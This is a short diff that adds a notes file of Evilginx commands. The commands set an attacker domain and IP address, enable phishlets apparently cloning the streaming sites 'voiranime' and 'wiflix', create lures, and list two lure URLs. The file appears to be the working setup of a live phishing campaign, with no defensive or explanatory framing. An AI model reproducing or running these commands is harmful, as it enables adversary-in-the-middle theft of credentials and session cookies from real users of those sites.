@@ -1,0 +1,24 @@
+./build/evilginx -p phishlets/
+
+config domain hostinger.bz
+phishlets hostname voiranime hostinger.bz
+config ipv4 69.62.110.241
+phishlets enable voiranime
+lures create voiranime
+lures get-url {id}
+
+
+config domain hostinger.bz
+phishlets hostname wiflix hostinger.bz
+config ipv4 69.62.110.241
+phishlets enable wiflix
+lures create wiflix
+lures get-url {id}
+
+
+
+
+tmux attach -t evilginx
+
+https://animes.viewcity.support.gy/UpdEqZOn
+https://series.viewcity.support.gy/evHVxpEt
